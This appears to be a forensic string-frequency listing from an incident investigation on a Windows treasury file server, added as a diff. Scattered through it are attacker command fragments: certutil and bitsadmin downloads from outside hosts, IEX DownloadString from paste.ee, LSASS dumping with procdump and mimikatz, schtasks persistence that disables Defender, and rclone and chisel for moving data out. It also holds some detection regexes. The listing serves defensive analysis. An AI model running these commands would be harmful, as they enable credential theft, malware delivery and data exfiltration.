@@ -1,0 +1,1200 @@
+    102 adm.r.cruz
+     92 FromBase64String
+     80 \\fs01\Treasury
+     70 MiniDumpWriteDump
+     42 bitsadmin
+     35 schtasks
+     35 <REDACTED-B64>
+     31 certutil
+     23 schtasks.exe
+     17 DownloadString
+     13 [{"version":"1","timestampUTC":"2026-12-06T13:53:13.4673865Z","status":{"name":"SecureCommand_0","operation":"Command Execution Finished","status":"error","code":1,"formattedMessage":{"lang":"en-US","message":"Command execution finished, but failed because it returned a non-zero exit code of: '1'. The command had an error output of: 'Invoke-WebRequest : The underlying connection was closed: An une
+     13 ForceLogsInMiniDump
+     11 \\fs01\Treasury\Settlements
+     11 certutil.exe
+     11 bitsadmin.exe
+      9 "version":"1","timestampUTC":"2026-12-06T13:53:13.4673865Z","status":{"name":"SecureCommand_0","operation":"Command Execution Finished","status":"error","code":1,"formattedMessage":{"lang":"en-US","message":"Command execution finished, but failed because it returned a non-zero exit code of: '1'. The command had an error output of: 'Invoke-WebRequest : The underlying connection was closed: An unexp
+      9 + ... rkday=" + @(Get-CimInstance Win32_Process -Filter "Name=powershell.ex ...
+      9 }<REDACTED-B64>
+      9 procdump
+      8 SETTLE-20261206-0215.csv (\\fs01\Treasury\Settlements)
+      8 MiniDumpReadDumpStream
+      8 FInvoke-WebRequest : The underlying connection was closed: An unexpected
+      8 	99114.com
+      7 MiniDumpWrite	
+      7 431025082555Z0
+      7 361025083246Z0G1
+      7 061025083246Z
+      6 Win32_ProcessTrace
+      6 Settlements.lnk
+      6 ?<REDACTED-B64>
+      6 p9991170327700stddevhistogramcount60max
+      6 OnDownloadStringCompleted
+      6 ntdsutil_shadowcopy_access
+      6 MiniDumpWriteDumpFreeDiskSpace
+      6 MiniDumpWriteDumpFolder
+      6 MiniDumpWriteDumpError
+      6 MiniDump
+      6 Failed to call MiniDumpWriteDump: 
+      6 DownloadStringTaskAsync
+      6 DownloadStringCompletedEventArgs
+      6 comsvcs.dll
+      6  bitsadmin
+      6 20261025094958Z
+      5 schtasks /create /sc minu
+      5 rclone.exe
+      5 Microsoft.MiniDumpWriteDumpMilestone
+      5 Microsoft.MiniDumpWriteDumpFailedWithHRFailedWithHR
+      5 {"log.level":"info","@timestamp":"2026-12-07T04:24:11.926Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      5 Failed to call MiniDumpWriteDump for extra dump: 
+      5 <DownloadStringTaskAsync>b__219_1
+      5 <DownloadStringTaskAsync>b__0
+      5 DownloadStringCompletedEventHandler
+      5 DownloadStringAsyncCallback
+      5 DownloadStringAsync
+      5 CrossProcessMiniDump
+      5  bitsadmin	
+      5 =401MB >nul 2>schtasks /Chan8
+      5 361025083035Z0E1
+      5 20f43829911a4f2f706a7e1594508d3e6b28bf810dac72"
+      5 061025083035Z
+      4 WMI|Win32_Processor
+      4 Win32_Process
+      4  velociraptor-client.agenticir.si0
+      4 v42299111d64c
+      4 Treasury
+      4 Settlements
+      4 Sender: Connected to https://velociraptor-client.agenticir.si/control after waiting for limiter for 0s
+      4 sekurlsa
+      4 Rubeus.PSUO
+      4 remove_DownloadStringCompleted
+      4 ref:Win32_Processor
+      4 ><REDACTED-B64>
+      4 Receiver C.a6836ef7ad698993: Connected to https://velociraptor-client.agenticir.si/reader after waiting for limiter for 0s
+      4 p99911005400260
+      4 N 610250830
+      4 MiniDumpWithThreadInfo
+      4 MiniDumpType
+      4 mimikatz
+      4 Lua:PeOriginalName!rclone.exe
+      4 >Invoke-WebRequest : The underlying connection was closed: An un
+      4 Get("Win32_Process6\
+      4 f!schtasks.exe.mui
+      4 f!schtasks.exe
+      4 <DownloadStringTaskAsync>b__219_2
+      4 /C schtasks /create /tn
+      4 certutil -hash
+      4 \certutil.exe
+      4 Awolf has encrypted all files.deleteshadows/all/quietschtasks/create/s/tntemp\pay
+      4 add_DownloadStringCompleted
+      4 _9911x`
+      4  7af96f46d83c1946797de99112a45fca
+      4 20261025074509Z
+      4 &099115FB808626
+      3 WriteMiniDump
+      3 %windir%\PSEXESVC.exe
+      3 Win32_ProcessStopTrace
+      3 Win32_ProcessStartTrace
+      3 <ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process>d__30
+      3  velociraptor-client.agenticir.si0Y0
+      3               "value": -2.4077799119167
+      3               "value": -0.320087199911258
+      3 |svchost.exe|explorer.exe|reg.exe|dllhost.exe|notepad.exe|regsvr32.exe|userinit.exe|regedit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|hh.exe|write.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc.exe|mspaint.e
+      3 start gg.lnksekurlsa::logonpasswords$
+      3 s&<`@k999114.comk9crui
+      3 -S:Invoke-WebRequest -Uri ""
+      3 (= Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.112.233.199/share/
+      3 Settlements\SETTLE-20261206-0215.csv
+      3 sekurlsa::logon
+      3 SCRIPT:PowerShell/Mikatz!invoke-mimikatz
+      3 SCPT:PowerShell/DownloadString
+      3 \schtasks.exe
+      3 schtasks /delete /tn *lucky* /fs
+      3 schtasks /delete /tnk
+      3 schtasks /Delete /TN "Acc" /F >nul 2>&1'
+      3 schtasks /create /tn "windowsupdate"N
+      3 schtasks /create /tn "
+      3 schtasks /create /sc minute /mo 5 /tn "selfsec" /tr c:\users\public\vpn-client-
+      3 !&schtasks /Create /SC MINUTE /MO 15 /TNs
+      3 @schtasks
+      3 SaveHungMiniDumps
+      3 S-1-15-2-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672
+      3 #).Run "cmd.exe /c certutil -decode %temp%\\
+      3 Rubeus.^
+      3 R_<REDACTED-B64>.2540.3121531400.550
+      3     return [System.Security.Cryptography.X509Certificates.X509Certificate2]([System.Convert]::FromBase64String($CertStr))
+      3 ref:Win32_Process
+      3 <REDACTED-B64>.2686.2436548461.720
+      3 rclone
+      3 PTreasury\Settlements)6
+      3 procdump.exe -accepteula -ma lsass
+      3 p6)>.59412?17e-5:.09911:.00403	e
+      3 p2ce79b16195c1b5e67bf00199117av
+      3 o.Get("Win32_ProcessStartup").SpawnInstance_(	u
+      3 November close sign-off is pending. Operating cash in the existing CFO snapshot is AED 4.62m against the AED 3m minimum liquidity covenant. Do not use the safeguarded-funds balance until the Treasury and Finance sources are reconciled.
+      3 MiniDumpWithProcessThreadData
+      3 MiniDumpWithHandleData
+      3 MiniDumpWithFullMemoryInfo
+      3 MiniDumpWithFullMemory
+      3 {"log.level":"info","@timestamp":"2026-12-07T04:20:11.913Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-
+      3               "key": "2ce79b16195c1b5e67bf00199117a369",
+      3 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\\
+      3 IO.MemoryStreamFromBase64StringSw
+      3  "(Invoke-WebRequest -Uri '-l
+      3 Invoke-WebRequest : The underlying connM
+      3 invoke-mimikatz
+      3 If wmi.ExecQuery("SELECT * FROM Win32_Process WHERE Name='"I
+      3 &h@LTreasury\Settlements
+      3 gpo_schtasks
+      3 GetObject("winmgmts:Win32_Process")chr(
+      3 gbftinsj.sys &echo carai>> "%PRO%upvariable%setx.exe UPLKVARIABLE "http&&bitsadmin /transfer a%RANDOM% /Dow
+      3 function Invoke-WebRequestWithRootCaVerification
+      3 fschtasks /
+      3 ::FromBase64String[%"%'%( ]+([%w+/=]+)
+      3 f!comsvcs.dll
+      3 f!bitsadmin.exe
+      3 F879911\
+      3 e66d8213-210c-42e8-9911-e3171f34a171
+      3 /c schtasks /create /sc onstart /tn "
+      3 cript.shell")oshell.run"bitsadmin/transfer8https://cdn.discordapp.<REDACTED-B64>.exe"&file,dontshowwindow,waituntilfinishedrunn.runfileclose
+      3 C_<REDACTED-B64>
+      3 [Convert]::FromBase64String('<REDACTED-B64>
+      3 CommonInit(): MiniDump failed to initialize
+      3 c!microsoft-w..-deployment_31bf3856ad364e35_10.0.26100.1591_9911b3995b0d6251
+      3 ?("cmd /c certutil.exe -urlcache -split -f ""http://18.159.59.253/cut/
+      3 chiselH
+      3 certutil_urlcache
+      3 && certutil -decode
+      3 & certutil -d
+      3 CD_<REDACTED-B64>.2672.1999115090.226
+      3 -c cd $env:tmp;Invoke-WebRequest 
+      3 /C bitsadmin /transfer myDownload /Download /Priority HIGH http://
+      3 /C bitsadmin /transfer myDow0
+      3  bitsadmin/transfer
+      3 bitsadmin /add
+      3 Bcertutil -urlcache -split -fc
+      3 B3B1C87991148361C90A1E60E68DE"
+      3 ARTEXNetworkStages.D
+      3 8jpillora/chisel
+      3 7c2991187d0f
+      3 34c10250-4e26
+      3 @167c699911240f1
+      3 1025026b57a8
+      3         $SignatureBytes = [System.Convert]::FromBase64String($Signature256)
+      3     $SignatureBytes = [System.Convert]::FromBase64String($Signature)
+      3 $Benjamin_DELPY_gentilkiwi_Did/mimikatz_kirbi_ticket:
+      3 $5317110250
+      2 yrclone config reconnectRCLONEgith
+      2 yaml:"kubeconfig_file"
+      2 :Y2V:Florian_Roth/sekurlsa
+      2 Y2V:Florian_Roth/MiniDumpT
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername.deferwrap1
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getUsername
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getProcessInfo
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getIOCounters
+      2 www.velocidex.com/golang/velociraptor/vql/windows.(*Win32_Process).getBinary
+      2 *windows.Win32_Process
+      2 \windows\ntds\ntds.dit
+      2 Win32_Processor
+      2 WerReportAddDump(hReport.get(), GetCurrentProcess(), GetCurrentThread(), WerDumpTypeMiniDump, nullptr, nullptr, 0)
+      2 VQL Function %v() is not implemented for this architecture (%v). It is only available for the following platforms %<REDACTED-B64> rows from stored result sets. This is a one stop show for retrieving stored result set for post processing.The directory service evaluated group memberships locally, because it was unable to contact a global catalog server.{Still Busy} The specified I/O request packet (
+      2 V{= objWMIService.Get("Win32_Process
+      2 ViewsOf_Microsoft_Management_Infrastructure_CimInstance_root_cimv2_Win32_Process
+      2 VID_03F0&PID_9911&MI_03
+      2 {"version":"1.0","timestampUTC":"2026-12-07T04:24:08.437Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T04:23:53.435Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      2 {"version":"1.0","timestampUTC":"2026-12-07T04:23:38.418Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T04:23:23.402Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      2 {"version":"1.0","timestampUTC":"2026-12-07T04:22:53.344Z","aggregateStatus":{"guestAgentStatus":{"version":"2.7.41491.1243","status":"Ready","formattedMessage":{"lang":"en-US","message":"GuestAgent is running and processing the extensions."},"lastStatusUploadMethod":"HostGA Plugin - Default","lastStatusUploadTime":"2026-12-07T04:22:38.342Z","updateStatus":{"expectedVersion":"2.7.41491.1243","stat
+      2 VEN_1000&DEV_00C8&SUBSYS_01991137
+      2 velociraptor-client.agenticir.si:443
+      2  velociraptor-client.agenticir.si
+      2 velociraptor-client.agenticir.si
+      2     "UTCAllow:::9911EF16C9FE0815": 1,
+      2 url%"certutil-decode
+      2             <Unproject package="Microsoft-Windows-Client-Desktop-Required-Package001020~31bf3856ad364e35~amd64~~10.0.26100.1" update="<REDACTED-B64>"/>
+      2 TryMiniDumpWriteDumpWithCrashpadInfo failed
+      2 tplmk.exe
+      2 .tostring("hh:mm")schtasks/T
+      2 t!#NRI:rclone_UserAgent
+      2 This is a beta field and requires enabling DeploymentReplicaSetTerminatingReplicas feature (enabled by default).Path is the part of URLs that include service endpoints, suffixes, and parameters to use for the current proxy request to service. For example, the whole request URL is http://localhost/api/v1/namespaces/kube-system/services/elasticsearch-logging/_search?q=user:kimchy. Path is _search?q=
+      2 T#enc#MiniDumpWriteDump
+      2 tecominchisel.com^
+      2 tce79b16195c1b5e67bf00199117a36n;
+      2 %system32%\certutil.exe;%system32%\cipher.exe;%system32%\dcdiag.exe;%system32%\dfsrdiag.exe;%system32%\dnscmd.exe;%system32%\dsacls.exe;%system32%\dsadd.exe;%system32%\dsdbutil.exe;%system32%\dsget.exe;%system32%\dsmgmt.exe;%system32%\dsquery.exe;%system32%\gpresult.exe;%system32%\licmgr.exe;%system32%\netdom.exe;%system32%\nltest.exe;%system32%\ntdsutil.exe;%system32%\rendom.exe;%system32%\repadm
+      2 %system32%\certutil.exe;%system32%\change.exe;%system32%\chglogon.exe;%system32%\chgport.exe;%system32%\csvde.exe;%system32%\devicecensus.exe;%system32%\djoin.exe;%system32%\dsacls.exe;%system32%\dsmgmt.exe;%system32%\dsregcmd.exe;%system32%\efsui.exe;%system32%\gpfixup.exe;%system32%\gpresult.exe;%system32%\klist.exe;%system32%\ksetup.exe;%system32%\ldifde.exe;%system32%\net1.exe;%system32%\nltes
+      2 start_time_procdump_a
+      2             <Stage package="Microsoft-Windows-Client-Desktop-Required-Package01~31bf3856ad364e35~amd64~en-US~10.0.26100.9974" update="7af96f46d83c1946797de99112a45fca"/>
+      2             <Stage package="Microsoft-Windows-Client-Desktop-Required-Package001020~31bf3856ad364e35~amd64~~10.0.26100.1" update="<REDACTED-B64>"/>
+      2 "source_lag_time":{"histogram":{"count":4,"max":1170327700,"mean":1008878600,"median":1169840500,"min":525505700,"p75":1170326975,"p95":1170327700,"p99":1170327700,"p999":1170327700,"stddev":279075754.9221268}}}},"winlog-winlog_winlogs-c86d13bb-5f03-4e98-8216-4145989da1c7":{"winlog-winlog_winlogs-c86d13bb-5f03-4e98-8216-4145989da1c7::winlog-winlog_winlogs-c86d13bb-5f03-4e98-8216-4145989da1c7":{"ba
+      2   SOFTWARE hive. The service, `schtasks` and the GUI all work from the
+      2 sInMiniDump/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""https://richmox.xyz/cn/Mhaedjy.exe"
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://18.179.111.240/
+      2 = Shell("cmd /c certutil.exe -urlcache -split -f ""http://13.231.238.12/
+      2 S.FromBase64String
+      2 SETTLE-20261206-0215.csv. 2h ago. \\fs01\Treasury\Settlements.
+      2 sekurlsa::tickets /exports
+      2 SCRIPT:Win32_Process
+      2 SCPT:PowerShell.FromBase64String
+      2  "schtasks /run /TN $
+      2 schtasksQ
+      2 schtasks.exY
+      2 schtasks.exe /create /tn "SystemHelperTask" /tr "%s" /sc onlogon /rl HIGHEST /fpowershell.exe -NoProfile -WindowStyle Hidden -EncodedCommand %s
+      2 schtasks.exe /Create /tn
+      2 schtasks /delete /tn "WindowsUpdate" /fs
+      2 schtasks /Delete /TN GoogleUpdateTaskMachineCore /Fschtasks /Delete /TN GoogleUpdateTaskMachineUA /Ftaskkill /IM browser.exe /F&
+      2 schtasks /delete /tn "
+      2 schtasks /Delete /F /TN rhaegals
+      2 schtasks /create /tn XN-DTZY /TRW
+      2 schtasks /Create /TN WinUpd /TR "\"%s\"" /SC ONLOGON /RL LIMITED /Fs
+      2 schtasks /create /tn "systemservicestools" /trs
+      2 schtasks /create /tn \s
+      2 ?schtasks /create /tn "microsoftedge
+      2 = "schtasks /create /tn
+      2 schtasks /Create /SC ONLOGON /RL HIGHEST /F /TN "SysCore" /TRreg add "HKLM\SOFTWARE\Policies\Microsoft\Windows Defender" /v DisableAntiSpyware /t REG_DWORD /d 1 /fZf
+      2 schtasks /create /sc daily /st %02d:
+      2 schtasks /create /ru "%s" /sc minu
+      2 ?"&schtasks/create/
+      2 schtasks/create
+      2 schtasks /create
+      2 schtasks /cre)
+      2 schtasks /ca
+      2 schtasks /c*
+      2 schtasks 3
+      2  schtasks /
+      2 schtasks"
+      2 "%s\bitsadmins
+      2 .Run("certutil -decode C:\ProgramData\~djXsfwEF.txt
+      2 	.run"bitsadmin/transfer8
+      2 Rubeus!MSRC
+      2 Rubeus
+      2             <Resolve package="Microsoft-Windows-Client-Desktop-Required-Package01~31bf3856ad364e35~amd64~en-US~10.0.26100.9974" update="7af96f46d83c1946797de99112a45fca"/>
+      2             <Resolve package="Microsoft-Windows-Client-Desktop-Required-Package001020~31bf3856ad364e35~amd64~~10.0.26100.1" update="<REDACTED-B64>"/>
+      2 request idtime-stampSNMPError(msgMaxSizerecovering{writes}/s{params}/sCHECKPOINTKEEP_NULLSrow[%d] %sINSERTBULKgo-mssqldbscan errorbinary(%d)smallmoneySMALLMONEYkrb5-realmKRB5CCNAME but have qualifierslevel_namedebug_dataprocess_id"INTERNAL"OutOfRangeElasticAPMsystem: %worigin: %wtarget: %w^registry$log\.json$config_direvent_namelog_recordmatch_typecandidateswhitespaceUnderscorepath %q %wParseAddr(
+      2 remote error: handshake failureio.prometheus.write.v2.Exemplario.prometheus.write.v2.Metadatamarshal ChunkedReadResponse: %wproto: nil %T is not extendableproto: bad default int32 %q: %vproto: bad default int64 %q: %vmap type in typeUnmarshaler in gogo.protobuf.proto.DoubleValuegogo.protobuf.proto.UInt64Valuegogo.protobuf.proto.UInt32Valuegogo.protobuf.proto.StringValueunsupported type for squash:
+      2 |regedit.exe|hh.exe|winhlp32.exe|bfsvc.exe|splwow64.exe|helppane.exe|svchost.exe|reg.exe|dllhost.exe|regsvr32.exe|userinit.exe|secedit.exe|calc.exe|taskmgr.exe|runonce.exe|certutil.exe|find.exe|winver.exe|ctfmon.exe|gpscript.exe|net.exe|powercfg.exe|lsass.exe|tcpsvcs.exe|msfeedssync.exe|taskeng.exe|drvinst.exe|mshta.exe|dllhst3g.exe|sdiagnhost.exe|werfault.exe|sfc.exe|upnpcont.exe|wiaacmgr.exe|mmc
+      2 ><REDACTED-B64> 
+      2 rclone.org
+      2 \rclone.exe
+      2 /rclone
+      2 raw.githubusercontent.com/ParrotSec/mimikatz/master/x64
+      2 R&399119
+      2 PTreasury\Settlements)V
+      2 PTreasury\Settlements)6X
+      2 P&schtasks/create/tn
+      2 :\programData\rclone.exe
+      2 \programdata\microsoft\azurewatson\.\procdump\x..\procdump.*.exe
+      2 procdump.exe
+      2 procdump64.exe
+      2 ppolestar/superclone/component
+      2 powershell_reflective_mimikatz
+      2 powershell Invoke-WebRequest p
+      2 powershell.exe -w hidden -exec bypass -command$filebase64= $filebase64prefix + $filebase64suffix;$file= [convert]::frombase64string([string]$filebase64exe';$desktop=[environment]::getfolderpath('desktop');schtasks /create /SC ONCE /TN 
+      2 powershell -Command "Invoke-WebRequest -Uri h
+      2 Platinum2M% 610250836
+      2 .php"&schtasks/create/f/tr"'%tmp%\
+      2 p99911005399915
+      2 O:S-1-5-21-2125119760-3374649821-188723107-2107G:DUD:AI(A;;FA;;;S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672)(A;OICIIO;GA;;;S-1-15-3-364329911-4150717405-3056445719-2033109410-984633417-3778061428-3365209672)(A;OICI;FA;;;S-1-5-21-2125119760-3374649821-188723107-2107)(A;OICIID;FA;;;SY)(A;OICIID;FA;;;BA)(A;OICIID;FA;;;S-1-5-21-2125119760-3374649821-188723107-21
+      2 onecoreuap\admin\enterprisemgmt\dmcertutils\lib\dmcertutils.cpp
+      2 !#OFN:schtasksC
+      2 !#OFN:rclone.exe
+      2 oe.schtasks /create /sc minu
+      2 \ntdsutil.exe
+      2 ntds.dit
+      2 New-Service
+      2 Must not set more than one ValidRequestValues.TimeAdded represents the time at which the taint was added. Added automatically during create or update if not set.<REDACTED-B64> pod affinity scheduling rules (e.g. co-locate this pod in the same node, zone, etc. as some other pod(s)).readOnly is Optional: Defaults to false (read/write). ReadOnly here will force the ReadOnly setting in VolumeMounts.re
+      2 mtlsaltsfipsDisk^lw$<REDACTED-B64>%s
+      2 mscorlibFromBase64String
+      2 MiniDumpWriteDump failed
+      2 @MiniDumpWriteDump
+      2 MiniDumpWithUnloadedModules
+      2 MiniDumpWithPrivateReadWriteMemory
+      2 MiniDumpWithoutOptionalData
+      2 MiniDumpWithIndirectlyReferencedMemory
+      2 MiniDumpWithDataSegs
+      2 MiniDumpWithCodeSegs
+      2 MiniDumpScanMemory
+      2 MiniDumpNormal
+      2 .MiniDumpIOCallback.
+      2 MiniDumpFilterModulePaths
+      2 MiniDumpFilterMemory
+      2 MiniDumpAuxiliaryDlls
+      2 mimikatz.py
+      2 mimikatz_pattern
+      2 _mimikatz
+      2 mimikatz"
+      2 m32\cmd.exe/cschtasks/create/scminute/
+      2 m32\cmd.exe/ccertutil.exe-urlcache-split-f"https://
+      2 Lua:PeInternalName!rclone
+      2 {"log.level":"info","@timestamp":"2026-12-07T04:21:11.912Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","monitoring":{"dataset":{"winlog-system_application-b8e28bec-b6c6-4bc5-828d-28b152c871d6":{"winlog-system_application-b8e28bec-b6c6-
+      2 {"log.level":"info","@timestamp":"2026-12-07T04:20:41.912Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/report/log.(*Repor
+      2 {"log.level":"info","@timestamp":"2026-12-07T04:15:11.918Z","message":"Non-zero metrics in the last 30s","component.id":"winlog-default","component.type":"winlog","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"winlog-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/mon
+      2 {"log.level":"info","@timestamp":"2026-12-07T04:01:11.867Z","message":"Non-zero metrics in the last 30s","component.id":"log-default","component.type":"log","component.binary":"filebeat","component.dataset":"elastic_agent.filebeat","log.source":"log-default","log.logger":"monitoring","log.origin":{"file.line":191,"file.name":"log/log.go","function":"github.com/elastic/beats/v7/libbeat/monitoring/r
+      2 localstate.keyo/41/tokens.txt-NoProfile -ExecutionPolicy Bypass -Command "IEX (New-Object Net.WebClient).DownloadString('g/screen/screen.bmp\Web Data\Cookies
+      2 {"level":"info","msg":"Starting HTTPCommunicator: HTTP Connector to [https://velociraptor-client.agenticir.si/]","time":"2026-12-07T03:25:48Z"}
+      2 lemetry baseline\r\n== Advanced audit policy\r\n== Process command line in 4688\r\n== PowerShell logging\r\n== NTLM auditing\r\n== Event log sizes and channels\r\n== Sysmon\r\n"}},{"name":"StdErr","status":"success","code":0,"formattedMessage":{"lang":"en-US","message":"Invoke-WebRequest : The underlying connection was closed: An unexpected error occurred on a send.\r\nAt C:\\ProgramData\\MizanCha
+      2 L68.63.129.16 59911 8	
+      2 k99911
+      2 .js;schtasks/delete/tn"+wscript.arguments(0)+"/f;wscript$env:tmp\
+      2 .js');schtasks/create/scminute/f/mo1/tr([system.text.encoding]::utf8.getstring($
+      2 json:"kubeconfig"
+      2 ject("wscript.shell").run"cmd/ccertutil-urlcache-split-fhttp
+      2 I_<REDACTED-B64>.2791.2860999115.290
+      2 IQ= GetObject("winmgmts:Win32_Process")showwindow = 
+      2 (ipconfig|curl|ping|wget|bitsadmin|certutil|schtasks|mshta|rundll32|regsvr32|msbuild|installutil|msiexec|sqltoolsps)
+      2 IoRetryAsMiniDump() failed, status: 0x%08x!
+      2 IoRetryAsMiniDump() - ContextSave: 0x%p, Thread: 0x%p, ProgressRoutine: 0x%p, TrapFrame: 0x%p
+      2 IoRetryAsMiniDump() completed.
+      2 IoRetryAsMiniDump() - BugCheckCode: 0x%08lx, BugCheckParameter1: 0x%08lx, BugCheckParameter2: 0x%08lx, BugCheckParameter3: 0x%08lx, BugCheckParameter4: 0x%08lx
+      2 "Invoke-WebRequest : The underlying connection was closed: An unexpected error occurred on a send.\r\nAt C:\\ProgramData\\MizanChain\\telemetry-baseline.ps1:181 char:5\r\n+     F
+      2 Invoke-WebRequest : The underlying+
+      2 Invoke-WebRequest
+      2 invoke-mimikatzwdigestdowngrade
+      2 invoke-massmimikatz
+      2             <Install package="Microsoft-Windows-Client-Desktop-Required-Package001020~31bf3856ad364e35~amd64~~10.0.26100.1" update="<REDACTED-B64>"/>
+      2 In order to be iterable, non-array objects must have a [Symbol.iterator]() method.Stereo3DVideoRenderModelayPressInvalid base URL: GamepadRightThumbstickButtonPressInvalid creativeCountAInvalid host parent fiber. This error is likely caused by a bug in React. Please file an issue.Feature_SWT_SInvalid modificationBlurCaptureact.providerErrorFeature_WindowServiceForStartScreenManagerAPInvalid namesp
+      2 (?i)(?:node(?:\.exe)?\s+-e\s*(?:\\+)?['"]?.{50,}|(?:/usr/bin/|/bin/)?(?:sh|bash)\s+-c\s*(?!.*yarn\.lock).*|curl\s*.*|wget\s*.*|certutil\s*.*|powershell\s*.*|cmd(?:\.exe)?\s+/c\s*.*)
+      2 /IM bitsadmin.exe /F
+      2     if [[ -z "${BASH_VERSION:-}" || "${BASH_VERSINFO[0]:-}" -gt 3 ]]; then Try enabling retry_on_failure config option to retry on retryable errors.attempted to process records for a partition not assigned to this consumercollector resource must be initialized before creating telemetry providersscalar oid metric '%s' has resource attribute '%s' which has indexed valueproblem with getting indexed d
+      2 If the webhook is running within the cluster, then you should use `service`.DEPRECATED - This group version of DaemonSet is deprecated by apps/v1/DaemonSet. See the release notes for more information. DaemonSet represents the configuration of a daemon set.Subject matches the originator of a request, as identified by the request authentication system. There are three ways of matching an originator;
+      2 i)(?:FromBase64String\(\s*['"]+|\s+-enc\s
+      2 Hvelociraptor/vql/windows.(*Win32_Process).getCmdLine
+      2 Hcall MiniDumpWriteD
+      2 \harddiskvolumeshadowcopy.+\certutil.exe$
+      2 HackTool:Win64/Rubeus.VGL!MTB
+      2 H_9911x`
+      2 = GetObject("winmgmts:Win32_ProcessStartup")getobject("winmgmts:win32_process" + 
+      2 \@= fso.OpenTextFile("C:\Windows\Temp\bi.bat", WR, True)powershell.exe -ExecutionPolicy bypass -noprofile -windowstyle hidden.DownloadString('https://paste.ee/r/4AIl0')
+      2 \\fs01\Treasury\Settlements\SETTLE-20261206-0215.csv
+      2 ::FromBase64String%s*%(%s*["']%$%{([%w_]+)%}["']%s*%)
+      2 FromBase64StringSleep
+      2 FromBase64Stringnovel by honorgoriot.controlsejectafterboot
+      2 @.FromBase64StringI
+      2 %:%:FromBase64String%(%'
+      2       "FormSign": "8323099111505494143",
+      2       "FormSign": "12114105199113010214",
+      2       "FormSign": "1119911540942789165",
+      2 For a variant that won't fail on overflow, use function "add_unchecked"expected fields ca_certificate_provider_instance and system_root_certs are missing in CommonTlsContext message: %+vfor k8s.container.cpu.node.utilization node setting is required. Check the readme on how to set the required settinghttps://github.com/open-telemetry/opentelemetry-collector-contrib/blob/v0.88.0/receiver/postgresql
+      2 f!certutil.exe
+      2 Failed to call MiniDumpWriteDump:Q
+      2 f99113F1BA7F0
+      2  executable command must be providedinvalid property name token without config.PropertyNameExtension set to truegrpctransport: unknown config name %q specified in ServerIdentifierExtensionMapIter.Next called on an iterator that does not have an associated map ValueNtCreateWaitCompletionPacket exists but NtCancelWaitCompletionPacket does notprometheus receiver: failed to unmarshal yaml to prometheu
+      2 exe.3980_vni/moc.makcilctsuj//:ptthdoyff.run"certutil.exe-urlcache-split-f"+jefraciixazyotp+""+fjwvto
+      2           Example: "root/cimv2/Win32_Process"
+      2 e}!\\.\root\cimv2")objWMIService.Get("Win32_Process")B
+      2 _environ("systemdrive")schtasks /create /sc minute /tn ""googleupdate+
+      2 eNJServer.exeDownloadStringN
+      2 E("cmd /c certutil.exe -urlcache -split -f ""https://random1.x24hr.com/k/Olusvpn.exe"C
+      2 DownloadStringOperationCompleted
+      2 \documents\rclone.exe
+      2 D	d_rclone()
+      2 d495a29911
+      2 /c schtasks /create /sc onlogon /tn de
+      2 /c schtasks /create /sc onlogon /tn/
+      2 /c schtasks /create /ru system /sc minute /mo/
+      2 contentionsinuse_<REDACTED-B64>-512/224SHA-512/256BLAKE2s-256BLAKE2b-256BLAKE2b-384BLAKE2b-512statefulsetrolebindingclusterrolekube-<REDACTED-B64>:SecretName:ObjectMeta:SecretFile:SignerName:Conditions:v1.ListMeta&ConfigMap{BinaryData:VolumeMount&Container{WorkingDir:Terminated:FinishedAt:StopSignal:&Endpoints{FileKeyRef:EventSourceEventSeries&EventList{TargetWWNs:VolumeName:Repository:IntOrString
+      2 comsvcs.dllW
+      2  -Command ""{Invoke-WebRequest -Uri 
+      2 cmd.exe /c schtasks /delete /tn "elitraupdater" /fc
+      2  ("cmd.exe /c certutil
+      2 cmd /c certutil -urlcache -f -split 1I
+      2 chiselhld.top^
+      2 chisel.exe
+      2 chisel
